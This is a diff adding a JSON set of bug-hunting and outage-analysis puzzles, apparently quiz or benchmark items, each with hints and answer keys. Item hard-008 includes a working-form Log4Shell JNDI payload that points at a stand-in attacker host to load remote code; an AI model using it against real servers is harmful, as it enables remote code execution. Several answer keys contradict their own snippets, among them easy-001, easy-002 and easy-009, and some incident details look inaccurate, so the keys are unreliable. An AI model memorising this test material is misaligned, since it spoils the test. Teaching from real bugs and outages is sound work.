@@ -1,0 +1,441 @@
+[
+  {
+    "id": "easy-001",
+    "title": "The Invisible Line Break",
+    "description": "A CSV parsing library reports incorrect line numbers when reading files saved on Windows. A developer opens a Windows-style CSV file and notices the reported line count is exactly double what it should be. What is the bug?",
+    "code_snippet": "if (current == '\\r' || (current == '\\n' && lastChar != '\\r')) {\n    lineCounter++;\n}",
+    "canonical_answer": "The condition increments lineCounter for both \\r and \\n characters. On Windows, line endings are \\r\\n — a two-character sequence. This causes each Windows line ending to be counted as two lines instead of one. The fix is to only increment on \\n.",
+    "accepted_answers": [
+      "counts \\r and \\n separately",
+      "double counts windows line endings",
+      "\\r\\n counted twice",
+      "increments for both carriage return and newline"
+    ],
+    "hints": [
+      "Think about how different operating systems represent a new line.",
+      "Windows uses a two-character sequence to end a line. What happens if you count each character separately?",
+      "The condition triggers for \\r, and then triggers again for the \\n that immediately follows it in a Windows file."
+    ],
+    "difficulty": "easy",
+    "tags": ["off-by-one", "string-parsing", "line-endings"],
+    "language": "java"
+  },
+  {
+    "id": "easy-002",
+    "title": "The Backwards Collection",
+    "description": "A utility method named removeAll() is supposed to remove elements from a collection. However, in production, calling it actually keeps the matching elements and removes everything else. What is the bug?",
+    "code_snippet": "public static Collection removeAll(Collection collection, Collection remove) {\n    return ListUtils.removeAll(collection, remove);\n}",
+    "canonical_answer": "The method calls ListUtils.removeAll() but should call ListUtils.retainAll(). The implementation does the exact opposite of what the method name promises — it retains the elements to remove instead of removing them.",
+    "accepted_answers": [
+      "calls wrong method",
+      "should call retainAll not removeAll",
+      "wrong method name",
+      "semantically inverted",
+      "calls retainAll instead of removeAll"
+    ],
+    "hints": [
+      "Read the method name carefully, then read what it actually calls.",
+      "ListUtils has two relevant methods: removeAll and retainAll. What is the difference?",
+      "retainAll keeps elements that match. removeAll removes elements that match. Which one does this method use?"
+    ],
+    "difficulty": "easy",
+    "tags": ["wrong-method", "collections", "semantic-error"],
+    "language": "java"
+  },
+  {
+    "id": "easy-003",
+    "title": "The Silent Overflow",
+    "description": "A method that copies bytes between streams returns -1 when copying very large files (over 2GB), but callers cannot tell whether -1 means an error occurred or the copy was simply too large to report. What is the bug?",
+    "code_snippet": "public static int copy(InputStream input, OutputStream output) throws IOException {\n    long count = copyLarge(input, output);\n    if (count > Integer.MAX_VALUE) {\n        return -1;\n    }\n    return (int) count;\n}",
+    "canonical_answer": "When the byte count exceeds Integer.MAX_VALUE, the method silently returns -1 instead of throwing an exception. Callers have no way to distinguish a real error from a truncated large-copy result. The fix is to throw an ArithmeticException to clearly communicate the overflow.",
+    "accepted_answers": [
+      "returns -1 instead of throwing exception",
+      "silent overflow",
+      "should throw exception not return -1",
+      "integer overflow handled silently",
+      "caller cannot distinguish error from overflow"
+    ],
+    "hints": [
+      "What does -1 typically mean in Java I/O methods? Can it mean more than one thing here?",
+      "If a caller receives -1 from this method, how can they know if it was an error or an overflow?",
+      "The method signature says it can throw IOException. What should happen when the count is too large to fit in an int?"
+    ],
+    "difficulty": "easy",
+    "tags": ["integer-overflow", "error-handling", "silent-failure"],
+    "language": "java"
+  },
+  {
+    "id": "easy-004",
+    "title": "The Lost High Bits",
+    "description": "A utility for reading binary data produces corrupted values when reading 64-bit integers from a byte array. Small values are read correctly, but large numbers come back with their upper bits mangled. What is the bug?",
+    "code_snippet": "long low =\n    ((data[offset + 0] & 0xff) << 0) +\n    ((data[offset + 1] & 0xff) << 8) +\n    ((data[offset + 2] & 0xff) << 16) +\n    ((data[offset + 3] & 0xff) << 24);",
+    "canonical_answer": "The shift << 24 operates on an int, not a long. When byte & 0xff produces a value with the high bit set, shifting it left by 24 in int space causes sign extension, corrupting the upper bits of the long. The fix is to cast to long before shifting: ((long)(data[offset+3] & 0xff)) << 24.",
+    "accepted_answers": [
+      "missing long cast before bit shift",
+      "sign extension from int shift",
+      "shift happens in int space",
+      "should cast to long before shifting",
+      "integer sign extension corrupts bits"
+    ],
+    "hints": [
+      "What is the default type of arithmetic operations in Java when no cast is specified?",
+      "What happens to a signed integer when you shift it left by 24 bits and the high bit ends up set?",
+      "The result is being stored in a long, but the shift itself is happening in a smaller type. At what point should the promotion to long happen?"
+    ],
+    "difficulty": "easy",
+    "tags": ["bit-manipulation", "type-casting", "sign-extension"],
+    "language": "java"
+  },
+  {
+    "id": "easy-005",
+    "title": "The Trusting Number Parser",
+    "description": "A JSON library's number deserializer is supposed to only accept numeric tokens. However, it also silently converts string tokens to numbers instead of throwing a type error. A test passes a JSON string like \"123\" where a number is expected and it succeeds. What is the bug?",
+    "code_snippet": "switch (in.peek()) {\n    case NUMBER:\n    case STRING:\n        return new LazilyParsedNumber(in.nextString());\n    default:\n        throw new JsonSyntaxException(...);\n}",
+    "canonical_answer": "The switch case falls through from NUMBER to STRING, meaning both token types are accepted. String tokens should not be silently coerced into numbers — this masks type errors in JSON input. The case STRING branch should be removed so only NUMBER tokens are accepted.",
+    "accepted_answers": [
+      "case fall-through accepts string as number",
+      "should not accept STRING token",
+      "string coerced to number silently",
+      "remove case STRING",
+      "wrong token type accepted"
+    ],
+    "hints": [
+      "Look at which token types the switch statement handles. Is a STRING token supposed to reach this code path?",
+      "In a strictly typed JSON parser, should the string '\"123\"' and the number 123 be treated identically?",
+      "What would happen if case STRING was removed? Which branch would a string token fall into?"
+    ],
+    "difficulty": "easy",
+    "tags": ["type-coercion", "switch-fallthrough", "json-parsing"],
+    "language": "java"
+  },
+  {
+    "id": "easy-006",
+    "title": "The Timezone That Was Too Short",
+    "description": "A date parsing utility crashes with a StringIndexOutOfBoundsException when parsing timestamps that contain short timezone offsets like +00 or -05. Timestamps with full offsets like +0000 work fine. What is the bug?",
+    "code_snippet": "String timezoneOffset = date.substring(offset);\n// next line is missing\noffset += timezoneOffset.length();\nint hours = Integer.parseInt(timezoneOffset.substring(1, 3));\nint minutes = Integer.parseInt(timezoneOffset.substring(3, 5));",
+    "canonical_answer": "The code calls substring(3, 5) on a timezone string that may only be 3 characters long (e.g. +00). A padding step is missing: timezoneOffset should be padded to at least 5 characters before the substring calls. The fix is: timezoneOffset = timezoneOffset.length() >= 5 ? timezoneOffset : timezoneOffset + \"00\";",
+    "accepted_answers": [
+      "missing padding for short timezone offset",
+      "substring out of bounds on short offset",
+      "should pad timezone to 5 characters",
+      "missing string padding",
+      "short timezone causes index out of bounds"
+    ],
+    "hints": [
+      "What is the minimum length of a timezone offset string? Is +00 valid according to some timezone formats?",
+      "The code calls substring(3, 5) — what happens if the string is shorter than 5 characters?",
+      "What single line of code could ensure the timezone string is always at least 5 characters before the substring calls?"
+    ],
+    "difficulty": "easy",
+    "tags": ["string-manipulation", "off-by-one", "date-parsing"],
+    "language": "java"
+  },
+  {
+    "id": "easy-007",
+    "title": "The First Line That Never Gets Its Separator",
+    "description": "A Base64 encoder that is supposed to wrap output at a fixed line length works correctly for most lines — but the first line of encoded output is always missing its trailing newline separator. What is the bug?",
+    "code_snippet": "if (lineLength > 0 && pos > 0) {\n    System.arraycopy(lineSeparator, 0, buf, pos, lineSeparator.length);\n    pos += lineSeparator.length;\n}",
+    "canonical_answer": "The condition includes && pos > 0 which skips writing the line separator when the buffer position is 0 — which happens at the end of the first complete line. The fix is to remove the && pos > 0 guard so the separator is always written when lineLength > 0.",
+    "accepted_answers": [
+      "pos > 0 condition skips first separator",
+      "first line missing newline",
+      "remove pos > 0 guard",
+      "wrong condition skips line separator",
+      "off by one in separator condition"
+    ],
+    "hints": [
+      "When does pos equal 0 during encoding? At the start, or at the end of a complete line?",
+      "The condition has two parts. Which part is correct and which part is wrong?",
+      "If you removed the && pos > 0 check entirely, what would change about the output?"
+    ],
+    "difficulty": "easy",
+    "tags": ["off-by-one", "wrong-condition", "encoding"],
+    "language": "java"
+  },
+  {
+    "id": "easy-008",
+    "title": "The Header That Returns Null",
+    "description": "A CSV parser's getHeaderMap() method returns null when no headers are defined in the file. Callers expect an empty map in this case and crash with a NullPointerException downstream. What is the bug?",
+    "code_snippet": "public Map<String, Integer> getHeaderMap() {\n    return this.headerMap == null ? null : new LinkedHashMap<>(this.headerMap);\n}",
+    "canonical_answer": "The method returns null when headerMap is null, but callers expect an empty map. The null guard propagates null to the caller instead of returning a safe empty collection. The contract of the method should be to always return a map, never null.",
+    "accepted_answers": [
+      "returns null instead of empty map",
+      "null propagated to caller",
+      "should return empty map not null",
+      "null guard returns null",
+      "callers expect empty map not null"
+    ],
+    "hints": [
+      "What is the difference between returning null and returning an empty map to callers?",
+      "If a caller does getHeaderMap().size(), what happens when the method returns null?",
+      "Is it better for a collection accessor method to return null or an empty collection when there is no data?"
+    ],
+    "difficulty": "easy",
+    "tags": ["null-handling", "api-contract", "collections"],
+    "language": "java"
+  },
+  {
+    "id": "easy-009",
+    "title": "The Overzealous Locale Validator",
+    "description": "A locale parsing utility throws an IllegalArgumentException for locale strings like en-US-x-#Latn, even though these are perfectly valid Java 7 locale strings with script subtags. Older locale strings work fine. What is the bug?",
+    "code_snippet": "if (str.contains(\"#\")) {\n    throw new IllegalArgumentException(\"Invalid locale format: \" + str);\n}",
+    "canonical_answer": "The code rejects any locale string containing # but Java 7 introduced locale extensions that use # as part of the format (e.g. script and extension subtags). The validation is too strict — it was added as a workaround but instead breaks valid input. The fix is to remove this check entirely.",
+    "accepted_answers": [
+      "rejects valid Java 7 locale strings",
+      "overzealous validation",
+      "# check too strict",
+      "should remove the # check",
+      "blocks valid script subtag locales"
+    ],
+    "hints": [
+      "The comment says LANG-879 - Cannot handle Java 7 script & extensions. What does that suggest about when this code was written?",
+      "Java 7 added new locale string formats. Could a character that was previously invalid become valid in a newer standard?",
+      "What is the simplest fix — add more parsing logic, or remove the restriction?"
+    ],
+    "difficulty": "easy",
+    "tags": ["validation", "backwards-compatibility", "locale"],
+    "language": "java"
+  },
+  {
+    "id": "easy-010",
+    "title": "The Wrong Length in the Phonetic Encoder",
+    "description": "A phonetic encoding algorithm produces incorrect results for words containing the letter sequence GIER — words that should sound like a J are being encoded differently. The bug is in one specific method call. What is it?",
+    "code_snippet": "} else if (contains(value, index + 1, 3, \"IER\")) {\n    result.append('J');\n}",
+    "canonical_answer": "The contains() method signature is (string, startIndex, length, matchString). The length argument is 3 but should be 4. Using length 3 reads only 3 characters starting at index+1, which may match a different substring than intended. The correct call should use length 4 to properly check for the IER sequence in context.",
+    "accepted_answers": [
+      "wrong length argument",
+      "length should be 4 not 3",
+      "reads wrong number of characters",
+      "off by one in length parameter",
+      "contains called with wrong length"
+    ],
+    "hints": [
+      "Look carefully at the contains() method signature — what does each parameter mean?",
+      "The method checks for the string IER which has 3 characters. But is the length parameter supposed to match the length of the search string?",
+      "Try mentally tracing what substring is actually being read with length 3 vs length 4."
+    ],
+    "difficulty": "easy",
+    "tags": ["off-by-one", "wrong-argument", "string-matching"],
+    "language": "java"
+  },
+  {
+    "id": "hard-001",
+    "title": "The Celebrity Who Broke the Server",
+    "description": "A social media platform works perfectly for millions of regular users. But whenever a single celebrity posts a photo, the servers become unresponsive within seconds. CPU spikes, queues back up, and the notification system collapses. Regular traffic resumes normally once the spike passes. The engineering team has already scaled horizontally — adding more servers did not help. What is the architectural problem?",
+    "code_snippet": null,
+    "canonical_answer": "This is the Thundering Herd problem caused by fan-out at scale. When a celebrity posts, millions of followers trigger simultaneous notifications, cache invalidations, and database queries at the exact same moment. Horizontal scaling does not help because all servers get hit at once. The fix requires fan-out queue sharding, write-time fan-out vs read-time fan-out strategies, and tiered caching to absorb the spike.",
+    "accepted_answers": [
+      "thundering herd",
+      "fan-out problem",
+      "simultaneous cache invalidation",
+      "celebrity fan-out at scale",
+      "write amplification from high-follower accounts"
+    ],
+    "hints": [
+      "The problem only happens with one specific type of user. What is different about a celebrity's account vs a regular user?",
+      "Adding more servers didn't help. That means the bottleneck isn't capacity — it's something about the timing of requests.",
+      "Think about what happens the moment a post is published. How many operations are triggered simultaneously, and can they be spread out over time?"
+    ],
+    "difficulty": "hard",
+    "tags": ["scalability", "fan-out", "caching", "thundering-herd"],
+    "language": "system-design"
+  },
+  {
+    "id": "hard-002",
+    "title": "The Outage That Took Down Half the Internet",
+    "description": "On June 8, 2021, Amazon, Reddit, Twitter, Twitch, The New York Times, and hundreds of other major websites went down simultaneously for about an hour. None of these companies had infrastructure failures. Their servers were running fine. Yet users worldwide saw error pages. What is the architectural problem that caused all of these independent companies to fail at the same time?",
+    "code_snippet": null,
+    "canonical_answer": "All of these companies depended on Fastly, a single CDN vendor, with no fallback. When Fastly experienced an internal failure, it became a Single Point of Failure for the entire internet segment depending on it. The companies' own servers were healthy, but traffic could not reach them because their CDN layer had collapsed. The fix requires multi-CDN redundancy or origin failover strategies.",
+    "accepted_answers": [
+      "single point of failure",
+      "CDN dependency with no fallback",
+      "all companies used the same CDN",
+      "no CDN redundancy",
+      "vendor dependency SPOF"
+    ],
+    "hints": [
+      "All affected companies had their own healthy servers. The problem was not inside any of their data centers. Where else does traffic pass through before reaching a server?",
+      "These companies are competitors — what shared infrastructure might they all be using?",
+      "If every company had a backup plan for when their CDN fails, would this outage have happened?"
+    ],
+    "difficulty": "hard",
+    "tags": ["single-point-of-failure", "CDN", "redundancy", "vendor-dependency"],
+    "language": "system-design"
+  },
+  {
+    "id": "hard-003",
+    "title": "The 11-Line Package That Broke the Internet",
+    "description": "On March 11, 2016, thousands of JavaScript projects worldwide — including the build pipelines for React and Babel — suddenly stopped building. The error was: npm ERR! 404 'left-pad' is not in the npm registry. No one had pushed a breaking change. No servers were down. A package that had only 10 GitHub stars had silently disappeared. What is the systemic architectural problem this exposed?",
+    "code_snippet": null,
+    "canonical_answer": "The npm ecosystem had a single point of failure at the package level: any developer could unpublish a package at any time, and there was no immutability guarantee. Thousands of production pipelines had transitive dependencies on an 11-line utility with no redundancy. This exposed a supply chain fragility where critical infrastructure depended on unpinned, mutable, third-party packages that could vanish without warning.",
+    "accepted_answers": [
+      "supply chain single point of failure",
+      "mutable package registry",
+      "transitive dependency on unpublished package",
+      "no package immutability",
+      "dependency supply chain fragility"
+    ],
+    "hints": [
+      "The package had only 11 lines of code. Why would something so small be a dependency for projects as large as React?",
+      "The developer was allowed to delete the package. Should a public registry allow that for packages that others depend on?",
+      "If you were designing npm, what policy would prevent this from happening?"
+    ],
+    "difficulty": "hard",
+    "tags": ["supply-chain", "dependency-management", "package-registry", "immutability"],
+    "language": "system-design"
+  },
+  {
+    "id": "hard-004",
+    "title": "The Regex That Took Down Stack Overflow",
+    "description": "On July 20, 2016, Stack Overflow went completely offline for 34 minutes. No deployment had happened. No server had crashed. The cause was traced to a single user submitting a post with a specific pattern of spaces and Unicode characters. Load balancers began marking all web servers as unhealthy, causing a full site outage. What happened?",
+    "code_snippet": "// Regex used to trim whitespace from posts:\n^[\\s\\u200c]+|[\\s\\u200c]+$",
+    "canonical_answer": "The post triggered catastrophic backtracking in a regular expression. The regex evaluated in near-infinite time against the crafted input, consuming 100% CPU on every web server. Because the homepage — used by load balancers for health checks — also evaluated this regex, all servers appeared unhealthy and were removed from rotation. This is a ReDoS (Regular Expression Denial of Service) attack. The fix is to use linear-time regex alternatives or set evaluation timeouts.",
+    "accepted_answers": [
+      "ReDoS",
+      "regex denial of service",
+      "catastrophic backtracking",
+      "regex caused 100% CPU",
+      "regular expression denial of service"
+    ],
+    "hints": [
+      "The input was a string with a specific repeating pattern of spaces. What kind of algorithm gets dramatically slower as the input grows?",
+      "The health check was hitting the homepage, which processed the malicious post. What is the relationship between the regex and the health check failure?",
+      "Look up 'catastrophic backtracking' in regex engines. What class of patterns is vulnerable?"
+    ],
+    "difficulty": "hard",
+    "tags": ["ReDoS", "regex", "denial-of-service", "health-checks", "cascading-failure"],
+    "language": "system-design"
+  },
+  {
+    "id": "hard-005",
+    "title": "The Backup That Was Never There",
+    "description": "On January 31, 2017, a GitLab engineer accidentally deleted the production database during a late-night maintenance operation. The team immediately went to restore from backups — and discovered the backup system had silently failed months earlier. 300GB of customer data was permanently lost. The backup system had been configured, monitored, and had never raised an alert. What systemic failures led to this outcome?",
+    "code_snippet": null,
+    "canonical_answer": "Two failures compounded: first, human error under stress caused the wrong directory to be deleted. Second, and more critically, the backup system had a misconfiguration that caused it to silently fail — it never actually wrote backups but also never alerted anyone. The team had never validated that backups could be restored. The systemic lesson is that untested backups are not backups — backup systems must be regularly restored in staging to verify they actually work.",
+    "accepted_answers": [
+      "backups were never tested",
+      "silent backup failure",
+      "unvalidated backup system",
+      "backup misconfiguration never alerted",
+      "untested disaster recovery"
+    ],
+    "hints": [
+      "The backup system was configured and running. Why did no one know it wasn't working?",
+      "Having a backup process is different from having working backups. What would have caught this gap?",
+      "Think about the difference between monitoring that a backup job ran vs monitoring that the backup can actually be restored."
+    ],
+    "difficulty": "hard",
+    "tags": ["disaster-recovery", "backup-validation", "silent-failure", "runbooks"],
+    "language": "system-design"
+  },
+  {
+    "id": "hard-006",
+    "title": "The Configuration Change That Locked Out the Entire Company",
+    "description": "On October 4, 2021, Facebook, Instagram, WhatsApp, and Messenger all went offline globally for over 7 hours. A routine maintenance operation on backbone routers triggered the outage. What made this especially catastrophic was that Facebook's own engineers were also locked out of internal tools and had to physically travel to data centers to fix it. What architectural decisions led to this?",
+    "code_snippet": null,
+    "canonical_answer": "A faulty BGP configuration change caused Facebook's DNS servers to be withdrawn from the internet. All external traffic immediately lost the ability to route to Facebook's infrastructure. The cascade worsened because Facebook's internal authentication and tooling infrastructure also depended on the same BGP routes — meaning engineers lost access to the very systems needed to fix the problem. The core issue was insufficient blast radius isolation: a single config change could simultaneously take down both the product and the tools used to repair it.",
+    "accepted_answers": [
+      "BGP misconfiguration",
+      "internal tools on same infrastructure as product",
+      "no blast radius isolation",
+      "DNS withdrawn via BGP",
+      "internal auth depended on same failed infrastructure"
+    ],
+    "hints": [
+      "The BGP change took down external traffic. But why did internal tools also stop working?",
+      "If your recovery tools use the same infrastructure as what you're trying to recover, what happens during an outage?",
+      "What should have been isolated or independent to allow engineers to respond even when the main product is down?"
+    ],
+    "difficulty": "hard",
+    "tags": ["BGP", "blast-radius", "infrastructure-isolation", "cascading-failure", "network-config"],
+    "language": "system-design"
+  },
+  {
+    "id": "hard-007",
+    "title": "The Recovery That Broke Everyone",
+    "description": "In 1990, AT&T's long-distance network — handling 70% of US long-distance calls — collapsed for several hours. The outage was not caused by a hardware failure or an external attack. It was caused by a software update deployed to the network's switching software. When one switch experienced a problem and began recovery, it triggered all neighboring switches to also begin recovery simultaneously, locking the entire network. What is the bug and the systemic failure?",
+    "code_snippet": "/* Recovery logic in switching software */\nswitch (event) {\n    case RECOVERY_SIGNAL:\n        if (neighbor_is_recovering) {\n            send_busy_signal();\n            break;  // exits switch, not the if\n        }\n        begin_recovery();\n}",
+    "canonical_answer": "A break statement inside an if clause nested within a switch exited the switch instead of the if block. This caused the recovery logic to behave incorrectly — switches signaled neighbors as busy during recovery, which triggered those neighbors to also begin recovery, cascading across the entire network. The systemic failure was deploying the update simultaneously to all switches with no staged rollout, meaning a single bug instantly affected every node.",
+    "accepted_answers": [
+      "break exits switch not if block",
+      "cascading recovery loop",
+      "simultaneous deployment to all nodes",
+      "no staged rollout",
+      "break statement scope error caused cascade"
+    ],
+    "hints": [
+      "In Java and C, what does break do when it is inside both an if and a switch? Which block does it exit?",
+      "The bug caused switches to signal their neighbors, which triggered those neighbors to react. What kind of failure pattern is this?",
+      "The bug was deployed to all switches at once. How would a staged rollout have changed the outcome?"
+    ],
+    "difficulty": "hard",
+    "tags": ["cascading-failure", "staged-rollout", "switch-statement", "network-recovery"],
+    "language": "system-design"
+  },
+  {
+    "id": "hard-008",
+    "title": "The Log That Executed Code",
+    "description": "In December 2021, security researchers discovered that a critical vulnerability in Apache Log4j — one of the most widely used Java logging libraries — allowed attackers to execute arbitrary code on any server that logged a user-controlled string. A username, a search query, or a User-Agent header was all that was needed. What is the root architectural flaw in Log4j that made this possible?",
+    "code_snippet": "// Example payload in a username field:\n${jndi:ldap://attacker.com/exploit}\n\n// Log4j would evaluate this as:\nlogger.info(\"User logged in: \" + username);",
+    "canonical_answer": "Log4j supported JNDI (Java Naming and Directory Interface) lookups inside log messages, allowing it to dynamically load and execute remote Java classes via LDAP. It treated user-controlled input as executable instructions rather than inert data. Any string that reached a log statement was an attack surface. The root flaw is conflating data and code — a logging library should never execute logic embedded in the strings it logs.",
+    "accepted_answers": [
+      "log4j evaluated user input as code",
+      "JNDI lookup in log messages",
+      "data treated as executable instruction",
+      "conflating data and code in logger",
+      "user input executed via JNDI lookup"
+    ],
+    "hints": [
+      "A logging library's job is to record strings. What should it never do with the content of those strings?",
+      "The ${...} syntax in Log4j triggered a lookup. What does it mean for a library to support 'lookups' in log messages?",
+      "If the logging library treated every logged string as pure data with no interpretation, would this vulnerability be possible?"
+    ],
+    "difficulty": "hard",
+    "tags": ["code-injection", "input-sanitization", "JNDI", "Log4Shell", "data-vs-code"],
+    "language": "system-design"
+  },
+  {
+    "id": "hard-009",
+    "title": "The Rocket That Reused Too Much",
+    "description": "On June 4, 1996, the Ariane 5 rocket exploded 40 seconds after launch on its maiden flight, destroying a $500M payload and a decade of development. The root cause was traced to a piece of software that had worked perfectly for years on the previous Ariane 4 rocket. No one had changed the code. What went wrong?",
+    "code_snippet": "// Guidance system: horizontal velocity stored as 64-bit float\n// converted to 16-bit signed integer for legacy hardware interface\nint16_t lateral_velocity = (int16_t) horizontal_velocity_64;\n// Ariane 4 max velocity: ~7 (safe)\n// Ariane 5 max velocity: >32767 (overflow, unhandled exception, guidance shutdown)",
+    "canonical_answer": "The guidance software was reused from Ariane 4 without re-validation against Ariane 5's performance envelope. Ariane 5 was significantly faster than Ariane 4, causing a horizontal velocity value that exceeded the maximum for a 16-bit signed integer (32,767). The overflow triggered an unhandled exception that shut down the guidance computer, causing the rocket to self-destruct. The systemic failure was software reuse without verifying that the original assumptions still held.",
+    "accepted_answers": [
+      "software reused without revalidation",
+      "integer overflow from higher velocity",
+      "64-bit float to 16-bit integer overflow",
+      "wrong assumptions after software reuse",
+      "reused code with invalid assumptions for new system"
+    ],
+    "hints": [
+      "The code worked perfectly on Ariane 4. What changed when it was used on Ariane 5?",
+      "The conversion is from a 64-bit float to a 16-bit integer. What is the maximum value a 16-bit signed integer can hold?",
+      "When reusing software in a new system, what should engineers verify about the original code's assumptions?"
+    ],
+    "difficulty": "hard",
+    "tags": ["integer-overflow", "software-reuse", "type-safety", "validation"],
+    "language": "system-design"
+  },
+  {
+    "id": "hard-010",
+    "title": "The Update That Bricked Millions of Machines",
+    "description": "On July 19, 2024, millions of Windows machines worldwide began crashing with a Blue Screen of Death simultaneously and entering boot loops. Airlines grounded flights. Banks went offline. Hospitals diverted patients. The cause was a routine content update from a cybersecurity vendor. The update file was only a few kilobytes. What systemic failures in the update pipeline caused one of the largest IT outages in history?",
+    "code_snippet": null,
+    "canonical_answer": "CrowdStrike pushed a defective channel file update to its Falcon sensor, which runs at kernel level (Ring 0) on Windows. Because the sensor operates in kernel space, a crash caused by the bad update resulted in an unrecoverable BSOD. The update bypassed staged rollout safeguards — it was deployed to all machines simultaneously worldwide. Recovery required manual intervention on each affected machine. The systemic failures were: running security software at kernel level without additional isolation, no staged canary deployment, and no automated rollback on crash detection.",
+    "accepted_answers": [
+      "no staged rollout",
+      "kernel level driver crashed on update",
+      "simultaneous global deployment",
+      "no canary deployment",
+      "kernel space update with no rollback"
+    ],
+    "hints": [
+      "The Falcon sensor runs at Ring 0 — the kernel level. Why does this make a crash worse than a crash in user space?",
+      "The update was pushed to every machine in the world at the same time. What deployment strategy would have caught this before global impact?",
+      "Recovery required manual access to each machine. What automated safeguard could have allowed machines to recover on their own?"
+    ],
+    "difficulty": "hard",
+    "tags": ["staged-rollout", "kernel-space", "update-pipeline", "blast-radius", "disaster-recovery"],
+    "language": "system-design"
+  }
+]
